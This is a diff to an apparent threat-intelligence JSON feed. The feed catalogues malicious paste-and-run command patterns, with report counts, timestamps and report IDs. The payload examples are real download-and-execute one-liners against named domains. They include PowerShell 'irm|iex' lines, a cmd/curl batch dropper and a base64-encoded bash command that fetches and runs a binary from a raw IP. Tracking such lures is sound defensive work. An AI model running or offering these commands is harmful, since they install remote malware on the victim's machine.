@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 16,
-    "ReportCount": 16,
+    "DistinctPayloadCount": 18,
+    "ReportCount": 18,
     "FirstSeen": "2026-12-01T08:27:00.377000+00:00",
-    "LastSeen": "2026-12-08T05:02:56.260000+00:00",
+    "LastSeen": "2026-12-08T05:53:55.712000+00:00",
     "ReportIds": [
       "cmx4fobbl003i0omlf8v0d8v9",
       "cmx4sw78x019d0omlc5gfwn1x",
@@ -21,7 +21,9 @@
       "cmxdykcp8033o0oml5bh629ee",
       "cmxdzk0g003fj0omlppnt0ez5",
       "cmxe1jqnt03uw0omlmos7cwtj",
-      "cmxe8guei04kd0oml720a2dy8"
+      "cmxe8guei04kd0oml720a2dy8",
+      "cmxe9uppp04ri0omlyleu2x12",
+      "cmxeaaf2704vl0omle8vmmyl3"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -38,6 +40,8 @@
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
+      "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
+      "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
       "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
       "irm 'codes-veri.beer/c785fa10b1ccf894'|iex;"
     ]
@@ -385,9 +389,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 40,
+    "ReportCount": 43,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-08T05:08:11.041000+00:00",
+    "LastSeen": "2026-12-08T05:55:20.449000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -428,7 +432,10 @@
       "cmxe8kaz704lr0omlqqg3dxsg",
       "cmxe8mf6k04nr0omlabl2oapg",
       "cmxe8mvtk04oj0omlre1nr1rm",
-      "cmxe8nl9o04pe0omljr6turqz"
+      "cmxe8nl9o04pe0omljr6turqz",
+      "cmxe9tssm04qg0oml8h54nqha",
+      "cmxeaa5tl04u90omlnlbdtxss",
+      "cmxeac8j404wh0omloc05bek7"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
@@ -716,6 +723,19 @@
     ],
     "PayloadExamples": [
       "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url https://cdnbox7258[.]com/ue/c/QeccJplA)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat"
+    ]
+  },
+  {
+    "Pattern": "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T05:59:21.318000+00:00",
+    "LastSeen": "2026-12-08T05:59:21.318000+00:00",
+    "ReportIds": [
+      "cmxeahed504za0oml6zcuw81d"
+    ],
+    "PayloadExamples": [
+      "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
     ]
   },
   {
